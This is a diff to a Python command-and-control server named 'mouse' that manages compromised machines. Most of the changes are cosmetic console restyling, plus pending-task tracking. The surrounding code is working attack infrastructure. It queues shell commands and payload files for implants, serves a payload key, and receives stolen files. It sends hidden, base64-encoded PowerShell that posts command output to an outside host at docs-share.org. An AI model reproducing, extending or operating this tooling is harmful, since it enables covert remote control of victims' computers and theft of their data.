@@ -35,7 +35,7 @@ RESULTS_PATH = '///results'
 UPLOAD_PATH = '/post/data/upload'
 INDEX_FILE = 'index.html'
 MODULES_DIR = 'modules'
-PROMPT = "[medium_purple1]mouse > [/]"
+PROMPT = "[grey50]mouse ► [/]"
 PROMPT_ACTIVE = False
 LAST_CMD = ""
 MODULES = {}
@@ -72,6 +72,7 @@ class Session:
         self.task_queue = []
         self.cmd_queue = []
         self.mode = 'raw'
+        self.pending_task = None
 
     def checkin(self):
         self.last_checkin = time.time()
@@ -115,14 +116,19 @@ class C2Handler(http.server.SimpleHTTPRequestHandler):
                 session = Session(SESSION_COUNTER, client_ip)
                 SESSIONS[SESSION_COUNTER] = session
                 SESSION_COUNTER += 1
-                log(f"[sky_blue2][+] New session from {client_ip}[/sky_blue2]")
+                log(f"[sky_blue2][♥︎] Session from {client_ip}[/sky_blue2]")
             
             session.checkin()
+
+            if session.pending_task:
+                name = session.pending_task
+                session.pending_task = None
+                log(f"[green3][⊹] Task delivered: {name}[/green3]")
 
             if session.task_queue:
                 task_file = session.task_queue.pop(0)
                 if os.path.exists(task_file):
-                    log(f"[grey74][+] Sending task: {task_file}[/grey74]")
+                    log(f"[grey74][⊹] Sending task: {task_file}[/grey74]")
                     with open(task_file, "rb") as f:
                         payload = f.read()
                     self.send_response(200)
@@ -130,6 +136,7 @@ class C2Handler(http.server.SimpleHTTPRequestHandler):
                     self.send_header('Content-Length', len(payload))
                     self.end_headers()
                     self.wfile.write(payload)
+                    session.pending_task = os.path.basename(task_file)
                     return
                 else:
                     log(f"[-] Task file not found: {task_file}")
@@ -137,7 +144,7 @@ class C2Handler(http.server.SimpleHTTPRequestHandler):
             if session.cmd_queue:
                 cmd = session.cmd_queue.pop(0)
                 cmd_bytes = cmd.encode('utf-8')
-                log(f"[grey74][+] Sending command: {cmd}[/grey74]")
+                log(f"[grey74][⊹] Executing: {cmd}[/grey74]")
                 self.send_response(200)
                 self.send_header('Content-type', 'text/plain')
                 self.send_header('Content-Length', len(cmd_bytes))
@@ -151,11 +158,11 @@ class C2Handler(http.server.SimpleHTTPRequestHandler):
             self.end_headers()
             return
 
-        log(f"[grey39][+] Request: {self.path} from {self.client_address[0]}[/grey39]")
+        log(f"[grey39][⊹] Request: {self.path} from {self.client_address[0]}[/grey39]")
 
         if self.path == '/pages/1/static/file':
             if os.path.exists(PAYLOAD_KEY_FILE):
-                log(f"[grey39][+] Serving Key: {PAYLOAD_KEY_FILE}[/grey39]")
+                log(f"[grey39][⊹] Serving Key: {PAYLOAD_KEY_FILE}[/grey39]")
                 with open(PAYLOAD_KEY_FILE, "rb") as f:
                     data = f.read()
                 self.send_response(200)
@@ -204,7 +211,7 @@ class C2Handler(http.server.SimpleHTTPRequestHandler):
                 with open(file_path, "wb") as f:
                     f.write(file_data)
                     
-                log(f"[sky_blue2][+] Downloaded: {file_name} -> {file_path}[/sky_blue2]")
+                log(f"[sky_blue2][⊹] Downloaded: {file_name} -> {file_path}[/sky_blue2]")
                 
                 self.send_response(200)
                 self.send_header('Content-Type', 'text/plain')
@@ -228,9 +235,9 @@ class C2Handler(http.server.SimpleHTTPRequestHandler):
                 session = get_session_by_ip(client_ip)
                 if session:
                     session.checkin()
-                    log(f"\n[bright_white][+] Output:\n{'-'*40}\n{decoded}\n{'-'*40}[/bright_white]")
+                    log(f"\n[red3][♱] [/red3][grey58]OUT:[/grey58]\n[grey50]{'════════'*10}[/grey50]\n{decoded}\n[grey50]{'════════'*10}[/grey50]")
                 else:
-                    log(f"\n[bright_white][+] Output:\n{'-'*40}\n{decoded}\n{'-'*40}[/bright_white]")
+                    log(f"\n[red3][♱] [/red3][grey58]OUT:[/grey58]\n[grey50]{'════════'*10}[/grey50]\n{decoded}\n[grey50]{'════════'*10}[/grey50]")
             
             try:
                 self.send_response(200)
@@ -272,7 +279,7 @@ def command_input_thread():
             base_cmd = parts[0].lower()
 
             if base_cmd == 'q':
-                console.print("[*] Shutting down...", style="red")
+                console.print("\n[*] Shutting down...", style="grey50")
                 os._exit(0)
 
             elif base_cmd == 'help':
@@ -291,9 +298,9 @@ def command_input_thread():
             
             elif base_cmd == 'sessions':
                 table = Table()
-                table.add_column("ID", style="sky_blue2", justify="center")
-                table.add_column("IP Address", style="plum3")
-                table.add_column("Last Checkin", style="green3")
+                table.add_column("ID", style="red3", justify="center")
+                table.add_column("IP Address", style="grey58")
+                table.add_column("Last Checkin", style="sky_blue2")
                 table.add_column("Mode", style="grey74", justify="center")
 
                 for s in SESSIONS.values():
@@ -308,7 +315,7 @@ def command_input_thread():
                         target_id = int(parts[1])
                         if target_id in SESSIONS:
                             CURRENT_SESSION_ID = target_id
-                            PROMPT = f"[medium_purple1]mouse ({target_id}) > [/]"
+                            PROMPT = f"[red3]𓊆{target_id}𓊇 TRAP ► [/]"
                         else:
                             console.print("[-] Invalid session ID", style="red")
                     except ValueError:
@@ -319,7 +326,7 @@ def command_input_thread():
 
             elif base_cmd == 'back':
                 CURRENT_SESSION_ID = None
-                PROMPT = "[medium_purple1]mouse > [/]"
+                PROMPT = "[grey50]MOUSE ► [/]"
                 continue
 
             elif base_cmd == 'modules':
@@ -346,7 +353,7 @@ def command_input_thread():
                     new_mode = parts[1].lower()
                     if new_mode in ('raw', 'ps'):
                         session.mode = new_mode
-                        console.print(f"[+] Mode set to: {new_mode}", style="sky_blue2")
+                        console.print(f"[⊹] Mode set to: {new_mode}", style="sky_blue2")
                     else:
                         console.print("[-] Invalid mode. Use 'raw' or 'ps'", style="red")
                 else:
@@ -362,20 +369,20 @@ def command_input_thread():
             if base_cmd in MODULES:
                 mod_path = MODULES[base_cmd]
                 session.task_queue.append(mod_path)
-                console.print(f"[+] Queued module: {base_cmd} ({mod_path})", style="sky_blue2")
+                console.print(f"[⊹] Queued module: {base_cmd}", style="grey50")
                 continue
 
             if base_cmd in PRESETS:
                 preset_cmd = PRESETS[base_cmd]
                 session.cmd_queue.append(preset_cmd)
-                console.print(f"[+] Queued: {base_cmd}", style="sky_blue2")
+                console.print(f"[⊹] Queued: {base_cmd}", style="grey50")
                 continue
 
             if base_cmd == 'task':
                 if len(cmd) > 5:
                     task_file = cmd[5:].strip()
                     session.task_queue.append(task_file)
-                    console.print(f"[+] Queued task: {task_file}", style="sky_blue2")
+                    console.print(f"[⊹] Queued task: {task_file}", style="grey50")
                 else:
                     console.print("[-] Usage: task <filename>", style="red")
             
@@ -395,20 +402,20 @@ def command_input_thread():
                     encoded_cmd = base64.b64encode(raw_ps.encode('utf-16le')).decode('utf-8')
                     ps_cmd = f'powershell -nop -w hidden -enc {encoded_cmd}'
                     session.cmd_queue.append(ps_cmd)
-                    console.print(f"[+] Queued download: {remote_path}", style="sky_blue2")
+                    console.print(f"[⊹] Queued download: {remote_path}", style="sky_blue2")
                 else:
                     console.print("[-] Usage: download <remote_path>", style="red")
 
             else:
                 if session.mode == 'raw':
                     session.cmd_queue.append(cmd)
-                    console.print(f"[+] Queued: {cmd}", style="sky_blue2")
+                    console.print(f"[⊹] Queued: {cmd}", style="sky_blue2")
                 else:
                     raw_ps = f'[System.Net.ServicePointManager]::Expect100Continue = $false; $o=({cmd} *>&1 | Out-String); if ([string]::IsNullOrEmpty($o)) {{ $o = " " }}; $b=[System.Text.Encoding]::UTF8.GetBytes($o); iwr https://docs-share.org///results -UseBasicParsing -Method POST -Body $b'
                     encoded_cmd = base64.b64encode(raw_ps.encode('utf-16le')).decode('utf-8')
                     ps_cmd = f'powershell -nop -w hidden -enc {encoded_cmd}'
                     session.cmd_queue.append(ps_cmd)
-                    console.print(f"[+] Queued: {cmd}", style="sky_blue2")
+                    console.print(f"[⊹] Queued: {cmd}", style="sky_blue2")
 
         except EOFError:
             break
